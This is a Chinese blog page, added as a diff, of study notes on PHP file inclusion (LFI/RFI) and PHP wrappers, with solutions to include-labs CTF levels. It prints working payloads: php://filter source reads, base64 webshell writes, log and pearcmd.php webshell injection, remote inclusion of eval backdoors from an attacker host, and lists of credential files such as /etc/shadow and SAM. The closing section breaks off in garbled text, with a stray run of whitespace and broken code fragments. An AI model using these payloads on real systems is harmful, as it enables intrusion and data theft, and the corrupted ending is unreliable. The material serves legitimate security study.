@@ -1,0 +1,1946 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>文件包含与 PHP 伪协议 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>文件包含与 PHP 伪协议</span></div>
+    <h1 class="board-h1">文件包含与 PHP 伪协议</h1>
+    <div class="board-meta">LFI / RFI / PHP Wrappers &nbsp;·&nbsp; 3 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">include / require 的本地与远程包含，php://filter、data://、日志与 Session 包含，FilterChain 与 error-based oracle，附 include-labs 逐关记录。</p>
+    <div class="board-topics">
+        <span class="board-chip">包含原理与分类</span>
+        <span class="board-chip">include / require_once</span>
+        <span class="board-chip">php://input</span>
+        <span class="board-chip">php://filter</span>
+        <span class="board-chip">data:// / http(s)://</span>
+        <span class="board-chip">日志包含 Getshell</span>
+        <span class="board-chip">Session 文件包含</span>
+        <span class="board-chip">FilterChain: THE_END_OF_LFI</span>
+        <span class="board-chip">error-based oracle</span>
+        <span class="board-chip">pearcmd.php / opcache</span>
+        <span class="board-chip tool">filter链</span>
+        <span class="board-chip tool">liffy-master</span>
+        <span class="board-chip tool">php_filter_chains_oracle_exploit-main</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">文件包含知识体系</a> <span class="board-count">原理、分类、相关函数、伪协议总结、绕过限制</span></li>
+        <li><a href="#src-1">include-labs 靶场 WriteUp</a> <span class="board-count">Level 0 ~ Level 23 关卡信息与解法</span></li>
+        <li><a href="#src-2">NewStarCTF include 0。0 题解</a> <span class="board-count">题目源码、分析、解法与 Flag</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">文件包含知识体系</h2>
+            <p class="board-src-note">原理、分类、相关函数、伪协议总结、绕过限制</p>
+            <div class="content md-body">
+<h2>文件包含</h2>
+<h3>一、文件包含原理</h3>
+<p>文件包含漏洞是指攻击者利用应用程序中<strong>动态包含文件</strong>的功能，通过控制<strong>包含文件的路径或文件名</strong>，让服务器执行<strong>非预期的文件内容</strong>，从而获取敏感信息或执行恶意代码。</p>
+<p><strong>核心原因</strong>：开发者在代码中使用文件包含函数时，<strong>==包含的文件名可以由用户控制==</strong>，且没有做充分的过滤和限制。</p>
+<p>在Web开发中，为了提高代码的<strong>复用性</strong>和<strong>可维护性</strong>，通常会把公共的代码（如页头、页脚、数据库配置文件）写入单独的文件，然后在需要的地方通过包含函数引入。如果这个<strong>包含路径是动态的且由用户输入决定</strong>，就可能导致文件包含漏洞。</p>
+<p><strong>举个栗子</strong>：</p>
+<pre><code class="language-php">&lt;?php
+    $file = $_GET['file'];
+    include($file);
+?&gt;
+</code></pre>
+<p>正常访问 <code>?file=header.php</code>，但在<code>?file=</code>后面可以接任意文件路径，从而<strong>读取任意文件</strong>或<strong>执行任意代码</strong>。</p>
+<h4>include的文件查找路径（Level 0）</h4>
+<p>被包含文件先按参数给出的路径寻找。如果没有给出目录（只有文件名），则按照 <code>include_path</code> 指定的目录寻找。如果在 <code>include_path</code> 下没找到该文件，则 <code>include</code> 最后才在调用脚本文件所在的目录和当前工作目录下寻找。</p>
+<p>如果定义了路径（绝对路径或 <code>./</code> <code>../</code> 开头的相对路径），<code>include_path</code> 会被<strong>完全忽略</strong>。例如 <code>../</code> 开头时，解析器会在当前目录的父目录下寻找该文件。</p>
+<h4>文本包含 vs 代码执行（Level 0）</h4>
+<p>==<strong>被包含的文件是否能被执行只取决于其文件内容</strong>==。即使文件后缀是 <code>.txt</code>（如 <code>phpinfo.txt</code>），只要内容符合PHP代码规范（在 <code>&lt;?php ?&gt;</code> 标记之中），包含后就会被解析执行。而直接通过浏览器URL访问 <code>.txt</code> 文件时，服务器会直接返回文本内容而不会解析。</p>
+<blockquote>
+<p><strong>实践（Level 0）</strong>：<code>include($_GET['wrappers'])</code> — 无任何过滤的基础关卡，可以自由测试各种包含姿势，包含 <code>phpinfo.txt</code>、<code>backdoor.txt</code> 等。直接访问 <code>DemoFlag.txt</code> 能看到flag文本内容，但用 <code>?wrappers=DemoFlag.txt</code> 包含时却看不到——因为里面的 <code>flag{...}</code> 不是PHP代码，被直接输出在了页面源码里。</p>
+</blockquote>
+<hr />
+<h3>二、文件包含的分类</h3>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">类型</th>
+<th>特点</th>
+<th>利用方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">本地文件包含（LFI）</td>
+<td>包含<strong>服务器本地文件</strong></td>
+<td>读取敏感文件、配合文件上传Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">远程文件包含（RFI）</td>
+<td>包含<strong>远程服务器上的文件</strong></td>
+<td>直接包含远程恶意文件Getshell</td>
+</tr>
+</tbody>
+</table>
+<h4>LFI与RFI的本质区别（Level 12）</h4>
+<p><strong>LFI（Local File Inclusion）</strong>：打开并包含本地文件的行为，是最常见的文件包含漏洞形式。前面关卡中几乎所有演示都是LFI（如包含 <code>phpinfo.txt</code>、<code>backdoor.txt</code>）。后续的日志文件包含、Session文件包含、FilterChain、临时文件包含等都属于LFI范畴。</p>
+<p><strong>RFI（Remote File Inclusion）</strong>：读取并执行远程服务器上文件。相比LFI，远程服务器文件的可控性更高，危害更大，但条件也更苛刻——<strong>极度依赖 <code>allow_url_include = On</code></strong>。HTTP/HTTPS协议是最直观的RFI形式；使用data协议生成字符串然后包含，本质上也是一种"远程包含"。</p>
+<blockquote>
+<p><strong>实践（Level 12）</strong>：<code>include('https://gitee.com/Probius/PHPinclude-labs/raw/main/RFI')</code> — 代码中已经预先包含了一个远程RFI文件（<code>&lt;?php @eval($_POST['a']); ?&gt;</code>），可直接POST <code>a=system('cat /flag');</code> 执行命令。本关帮助理解LFI与RFI的区别：LFI包含本地文件，RFI包含远程文件且极其依赖 <code>allow_url_include=On</code>。</p>
+</blockquote>
+<hr />
+<h3>三、相关函数</h3>
+<p>PHP中引发文件包含漏洞的函数：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">函数</th>
+<th>说明</th>
+<th>区别</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;"><code>include()</code></td>
+<td>包含并运行指定文件</td>
+<td>文件不存在时<strong>警告</strong>，程序继续执行</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>include_once()</code></td>
+<td>同include</td>
+<td>只包含一次，避免重复</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>require()</code></td>
+<td>包含并运行指定文件</td>
+<td>文件不存在时<strong>致命错误</strong>，程序终止</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>require_once()</code></td>
+<td>同require</td>
+<td>只包含一次，避免重复</td>
+</tr>
+</tbody>
+</table>
+<p><strong>==include和require的区别==</strong>：include在出错时只出<strong>警告（Warning）</strong>脚本继续运行；require在出错时出<strong>致命错误（Fatal Error）</strong>脚本停止。</p>
+<h4>其他支持封装协议的文件系统函数（Level 10 / Level 11）</h4>
+<p>PHP手册中明确说明："PHP带有很多内置URL风格的封装协议，可用于类似 <code>fopen()</code>、<code>copy()</code>、<code>file_exists()</code> 和 <code>filesize()</code> 的文件系统函数。"除了include/require系列，以下文件系统函数同样支持封装协议，在文件包含题目中也可能被考察：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">函数</th>
+<th>功能</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;"><code>file_get_contents()</code></td>
+<td>将整个文件读入一个字符串</td>
+<td>支持所有封装协议，对应Read操作</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>file_put_contents()</code></td>
+<td>将数据写入文件</td>
+<td>对应过滤器中的Write方法，可用于写shell</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>file()</code></td>
+<td>把整个文件读入一个数组中</td>
+<td>支持封装协议</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>readfile()</code></td>
+<td>读取文件并写入输出缓冲</td>
+<td>支持封装协议</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>fopen()</code></td>
+<td>打开文件或者URL</td>
+<td>如果filename是"scheme://..."格式，则被当成URL处理</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong>实践（Level 10）</strong>：<code>file_get_contents($file)</code> + 输出过滤——若读取内容含 <code>flag</code> 关键字则拒绝输出。利用filter编码绕过检测：<code>?file=php://filter/string.rot13/resource=/flag</code> 或 <code>?file=php://filter/read=convert.base64-encode/resource=/flag</code>。正则未区分大小写，<code>string.toupper</code> 也可用。</p>
+<p><strong>实践（Level 11）</strong>：<code>file_put_contents($filename, $data)</code> + <code>$data</code> 过滤特殊字符（正则同Level 3，过滤 <code>flag~!@#$%^&amp;*()-_+=.</code>）。利用filter的write链+base64-decode写入一句话木马：GET <code>?filename=php://filter/write=convert.base64-decode/resource=backdoor.php</code>，POST <code>data=PD9waHAgZXZhbCgkX1BPU1RbJ2hlbGwnXSk7Pz4</code>（base64解码后为 <code>&lt;?php eval($_POST['hell']);?&gt;</code>）。</p>
+</blockquote>
+<h4>require_once / include_once 缺陷（Level 18）</h4>
+<p><code>include_once</code> 和 <code>require_once</code> 判断"同一个文件"的依据是<strong>文件的真实路径（realpath）</strong>。如果同一个物理文件通过不同路径被访问，就能绕过"只包含一次"的限制。</p>
+<p><strong>利用方式</strong>：利用 <code>/proc/self/root</code>（指向根目录 <code>/</code> 的符号链接）构造不同路径指向同一文件：</p>
+<pre><code class="language-html"># 第一次：flag.php已被include_once包含
+# 绕过第二次限制：用不同的路径字符串指向同一个物理文件
+?file=/proc/self/root/var/www/html/flag.php
+</code></pre>
+<p>参考文章：<a href="https://www.anquanke.com/post/id/213235">php源码分析 require_once 绕过不能重复包含文件的限制</a></p>
+<blockquote>
+<p><strong>实践（Level 18）</strong>：<code>include_once("flag.php")</code> + <code>include_once $_GET['file']</code> — flag.php已被include_once包含，需绕过 <code>include_once</code> 的重复包含限制。利用 <code>/proc/self/root</code> 构造不同路径指向同一文件：<code>?file=/proc/self/root/var/www/html/flag.php</code>，使realpath不同从而二次包含。</p>
+</blockquote>
+<hr />
+<h3>四、本地文件包含（LFI）</h3>
+<h4>原理</h4>
+<p>本地文件包含是指攻击者通过控制文件包含参数，<strong>读取或执行服务器本地的文件</strong>。</p>
+<h4>利用方式</h4>
+<p><strong>1. 读取敏感文件</strong></p>
+<pre><code class="language-html">http://example.com/?file=/etc/passwd
+http://example.com/?file=C:\Windows\System32\drivers\etc\hosts
+http://example.com/?file=/var/log/apache2/access.log
+</code></pre>
+<p>常见的敏感文件：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">Linux</th>
+<th style="text-align: center;">Windows</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;"><code>/etc/passwd</code></td>
+<td style="text-align: center;"><code>C:\Windows\system.ini</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/etc/hosts</code></td>
+<td style="text-align: center;"><code>C:\Windows\System32\drivers\etc\hosts</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/etc/shadow</code></td>
+<td style="text-align: center;"><code>C:\boot.ini</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/proc/self/environ</code></td>
+<td style="text-align: center;"><code>C:\Windows\repair\SAM</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/var/log/apache2/access.log</code></td>
+<td style="text-align: center;"><code>C:\Program Files\mysql\my.ini</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/root/.bash_history</code></td>
+<td style="text-align: center;"><code>C:\phpStudy\WWW\index.php</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/etc/php/7.4/apache2/php.ini</code></td>
+<td style="text-align: center;"><code>C:\xampp\htdocs\config.php</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/var/log/nginx/access.log</code></td>
+<td style="text-align: center;"><code>C:\xampp\apache\logs\access.log</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>/var/lib/php/sessions/sess_&lt;id&gt;</code></td>
+<td style="text-align: center;"><code>C:\phpStudy\tmp\tmp\sess_&lt;id&gt;</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>2. 读取PHP源代码</strong></p>
+<p>PHP文件被包含时会<strong>被解析执行</strong>，但可以使用php伪协议读取不解析的源代码。</p>
+<p><strong>3. 配合文件上传Getshell</strong></p>
+<p>如果存在文件上传功能（即使是图片上传），可以先上传一个<strong>图片马</strong>，再通过文件包含漏洞让PHP去<strong>==解析执行图片中的PHP代码==</strong>。</p>
+<pre><code>http://example.com/?file=./upload/shell.jpg
+</code></pre>
+<p><strong>4. 包含日志文件</strong></p>
+<p>服务器日志中会记录访问信息，如果攻击者将<strong>PHP代码写入User-Agent</strong>等请求头，然后包含日志文件，日志中的PHP代码就会被执行。</p>
+<pre><code class="language-html">User-Agent: &lt;?php @eval($_POST['cmd']);?&gt;
+</code></pre>
+<p>然后访问：</p>
+<pre><code>http://example.com/?file=/var/log/apache2/access.log
+</code></pre>
+<p><strong>5. 包含Session文件</strong></p>
+<p>PHP Session文件默认保存在 <code>/tmp/sess_&lt;session_id&gt;</code> 或者 <code>C:\phpStudy\tmp\tmp\sess_&lt;session_id&gt;</code>。如果攻击者能控制Session中的内容（例如用户名），可以将恶意代码写入Session，然后包含Session文件。</p>
+<pre><code class="language-html">http://example.com/?file=/tmp/sess_xxxxx
+</code></pre>
+<p><strong>6. 包含临时文件</strong></p>
+<p>PHP上传文件时会先存储临时文件，路径一般在 <code>/tmp/phpXXXXXX</code>。在文件被删除之前，如果找到临时文件名并包含它，可以执行上传的PHP代码。</p>
+<p><strong>7. 包含/proc/self/environ</strong></p>
+<pre><code class="language-html">http://example.com/?file=/proc/self/environ
+</code></pre>
+<p>在User-Agent中注入PHP代码，它会被写入 <code>/proc/self/environ</code>。</p>
+<h4>高级LFI利用技巧</h4>
+<p><strong>FilterChain：THE_END_OF_LFI（Level 16）</strong></p>
+<p>当 <code>allow_url_include=Off</code> 且 <code>allow_url_fopen=Off</code> 时，几乎所有封装协议都无法使用，但 <strong>php://filter 不受此限制</strong>。通过组合大量 <code>convert.iconv.*</code> 过滤器构造一条过滤链，利用字符编码转换过程中的"编排"特性，可以实现任意文件读取甚至代码执行。有现成的生成器工具可用。</p>
+<pre><code class="language-html">?file=php://filter/convert.iconv.UTF8.CSISO2022KR|...（大量iconv过滤器链）.../resource=flag.php
+</code></pre>
+<blockquote>
+<p><strong>实践（Level 16）</strong>：<code>($_GET['action'] ?? 'read') === 'read' ? readfile($_GET['file']) : include_once($_GET['file'])</code> + <code>allow_url_fopen=Off, allow_url_include=Off</code>。通过 <code>?action=read&amp;file=php://filter/read=convert.base64-encode/resource=flag.php</code> 读取源码，或使用FilterChain生成器构造完整利用链。</p>
+</blockquote>
+<p><strong>FilterChain error-based oracle（Level 17）</strong></p>
+<p>当无法直接回显文件内容时，利用FilterChain配合PHP错误实现<strong>侧信道逐字符盲读</strong>。通过构造特定过滤器链使PHP在处理不同字符时产生不同的错误行为（有报错 vs 无报错），逐个字符判断文件内容。</p>
+<p>工具：<a href="https://github.com/synacktiv/php_filter_chains_oracle_exploit">synacktiv/php_filter_chains_oracle_exploit</a></p>
+<blockquote>
+<p><strong>实践（Level 17）</strong>：<code>file($_POST['file'])</code> — 使用 <code>file()</code> 函数而非include，无法直接回显内容。利用FilterChain error-based oracle脚本逐字符盲读 <code>/flag</code> 文件，通过PHP错误侧信道判断每个字符。</p>
+</blockquote>
+<p><strong>opcache缓存利用（Level 19）</strong></p>
+<p>PHP的OPcache在启用 <code>file_cache_only=1</code> 时，会将编译后的PHP文件缓存为 <code>.bin</code> 文件到指定目录。通过phpinfo获取PHP版本、Zend Extension ID等信息，计算 <code>system_id = md5(PHP版本 + Zend Extension ID + Zend Bin ID)</code>，定位缓存文件路径进行读取。bin文件中可能夹杂原始PHP代码的字符串（含flag变量值）。</p>
+<p>条件：</p>
+<pre><code class="language-ini">opcache.enable=1
+opcache.validate_timestamps=0
+opcache.file_cache_only=1
+opcache.file_cache=/var/www/html/opcache
+</code></pre>
+<p><strong>pearcmd.php利用（Level 20）</strong></p>
+<p>Docker官方PHP镜像默认安装pear，<code>pearcmd.php</code> 位于 <code>/usr/local/lib/php/pearcmd.php</code>。当 <code>register_argc_argv = On</code> 时，PHP会将URL查询字符串以 <code>+</code> 为分隔符解析为 <code>$_SERVER['argv']</code>。如果存在文件包含漏洞，可以包含 <code>pearcmd.php</code>，利用其 <code>config-create</code> 命令写入恶意文件：</p>
+<pre><code>?file=/usr/local/lib/php/pearcmd.php&amp;+config-create+/&lt;?=@eval($_POST[cmd]);?&gt;+/tmp/shell.php
+</code></pre>
+<blockquote>
+<p>注：<code>register_argc_argv=On</code> 时，URL参数用 <code>+</code> 而非 <code>&amp;</code> 分隔。</p>
+</blockquote>
+<p>详见：<a href="https://www.leavesongs.com/PENETRATION/docker-php-include-getshell.html">docker-php-include-getshell</a></p>
+<p><strong>compress.zlib生成临时文件（Level 21）</strong></p>
+<p>PHP通过 <code>compress.zlib://</code> 协议包含远程压缩文件时，会先将文件下载到临时目录并解压。在临时文件删除前，通过竞争窗口包含该临时文件即可执行注入的PHP代码。</p>
+<p><strong>Nginx Fastcgi响应过大产生临时文件（Level 22）</strong></p>
+<p>Nginx + PHP-FPM架构中，当后端Fastcgi响应超过 <code>fastcgi_buffer_size</code> 和 <code>fastcgi_buffers</code> 阈值时，Nginx会将响应写入临时文件。如果攻击者能控制响应内容并获知临时文件路径，可通过文件包含执行。</p>
+<p>参考文章：https://tttang.com/archive/1384/</p>
+<hr />
+<h3>五、远程文件包含（RFI）</h3>
+<h4>原理</h4>
+<p>远程文件包含允许包含<strong>远程服务器上的文件</strong>。攻击者可以在自己的服务器上放置恶意PHP文件，然后让目标服务器包含并执行。</p>
+<h4>前提条件</h4>
+<p>需要 <code>php.ini</code> 中 <strong>==allow_url_include = On==</strong>（默认关闭）和 <strong>==allow_url_fopen = On==</strong>（默认开启）。</p>
+<h4>攻击示例</h4>
+<pre><code class="language-html">http://example.com/?file=http://攻击者IP/shell.txt
+</code></pre>
+<p>在攻击者的服务器上放置 <code>shell.txt</code>：</p>
+<pre><code class="language-php">&lt;?php @eval($_POST['cmd']);?&gt;
+</code></pre>
+<p>目标服务器包含此文件后，一句话木马直接在服务器上执行，<strong>即可用蚁剑连接</strong>。</p>
+<p><strong>注意</strong>：远程包含的文件中的PHP代码会被服务器<strong>==解析执行==</strong>，因此shell.txt中的 <code>&lt;?php ... ?&gt;</code> 会被执行。如果远程文件是 <code>.txt</code> 后缀，攻击者服务器不解析它，但目标服务器包含后仍会当作PHP解析。</p>
+<h4>HTTP/HTTPS协议细节（Level 4 / Level 5）</h4>
+<p>http/https协议默认通过HTTP 1.0的GET方法，以只读方式访问文件或资源。远程文件需要为<strong>可读的文本形式</strong>。</p>
+<p><strong>本机包含（Level 4）</strong>：<code>?wrappers=127.0.0.1/backdoor.txt</code> — 直接包含本机同目录下的后门文件。</p>
+<blockquote>
+<p><strong>实践（Level 4）</strong>：<code>include("http://".$_GET['wrappers'])</code> — 限定使用http协议。当前目录下有 <code>backdoor.txt</code>（<code>&lt;?php @eval($_POST['ctf']); ?&gt;</code>），用 <code>?wrappers=127.0.0.1/backdoor.txt</code> 本机包含该后门文件，再POST <code>ctf=system('cat /flag');</code> 即可执行命令。</p>
+</blockquote>
+<p><strong>远程包含（Level 5）</strong>：如果本地服务端文件有逻辑限制（如 <code>1==2</code> 才能执行），可以包含远程GitHub/Gitee上托管的木马文件来绕过本地代码逻辑：</p>
+<pre><code class="language-html">?wrappers=raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI
+</code></pre>
+<blockquote>
+<p><strong>实践（Level 5）</strong>：<code>include("http://".$_GET['wrappers'])</code> — 限定http协议。<code>challenge.txt</code> 中有 <code>1==2</code> 逻辑限制无法本地利用。直接包含远程RFI木马绕过：<code>?wrappers=raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI</code>（或Gitee源），再POST <code>a=system('cat /flag');</code>。</p>
+</blockquote>
+<hr />
+<h3>六、PHP伪协议</h3>
+<p>PHP提供了一系列内置的<strong>封装协议</strong>（Wrapper），可用于文件操作函数中，在文件包含漏洞中非常有用。</p>
+<h4>php://filter</h4>
+<p><strong>==读取文件源代码（不解析）==</strong>，这是最常用的伪协议之一。</p>
+<pre><code class="language-html">http://example.com/?file=php://filter/read=convert.base64-encode/resource=index.php
+</code></pre>
+<p><strong>原理</strong>：将目标文件内容以<strong>base64编码</strong>后输出，这样PHP代码就不会被执行，攻击者拿到base64后再解码即可看到源代码。</p>
+<p><strong>三种参数形式（Level 6）</strong>：</p>
+<pre><code class="language-html"># 形式一：read= 指定读链过滤器
+php://filter/read=convert.base64-encode/resource=flag.php
+
+# 形式二：write= 指定写链过滤器
+php://filter/write=convert.base64-decode/resource=shell.php
+
+# 形式三：无前缀，根据上下文自动应用读/写链
+php://filter/convert.base64-encode/resource=index.php
+
+# 多过滤器用 | 分隔
+php://filter/read=A|B|C/resource=flag.php
+</code></pre>
+<blockquote>
+<p><strong>实践（Level 6）</strong>：<code>include("php://".$_GET['wrappers'])</code> — php协议的Demo自由探索关卡，input和filter两种方式均可用。解法不唯一：① <code>?wrappers=input</code> + POST Raw <code>&lt;?= system('tac flag.???');?&gt;</code> 直接执行命令 ② <code>?wrappers=filter/convert.base64-encode/resource=flag.php</code> 读取php源码 ③ <code>?wrappers=filter//resource=/flag</code> 直接读取文本flag。</p>
+</blockquote>
+<p><strong>字符串过滤器（Level 8）</strong>：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">过滤器</th>
+<th>功能</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;"><code>string.rot13</code></td>
+<td>rot13变换编码</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>string.toupper</code></td>
+<td>转为大写字母</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>string.tolower</code></td>
+<td>转为小写字母</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>string.strip_tags</code></td>
+<td>去除HTML、PHP语言标签（PHP 7.3.0起已废弃）</td>
+</tr>
+</tbody>
+</table>
+<pre><code class="language-html">php://filter/string.rot13/resource=/flag
+php://filter/string.toupper/resource=/flag
+</code></pre>
+<blockquote>
+<p><strong>实践（Level 8）</strong>：<code>include("php://".$_GET['wrappers'])</code> — 使用字符串过滤器。<code>?wrappers=filter/string.rot13/resource=/flag</code> 可对纯文本 <code>/flag</code> 进行rot13编码读取，但对 <code>.php</code> 文件无效——rot13编码后破坏了 `<?php                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                ?></p>
+</blockquote>
+<pre><code>
+或者直接执行系统命令：
+
+```php
+&lt;?php system('whoami');?&gt;
+</code></pre>
+<p>或者写一句话木马到文件：</p>
+<pre><code class="language-php">&lt;?php                                                             ?&gt;'); ?&gt;
+</code></pre>
+<blockquote>
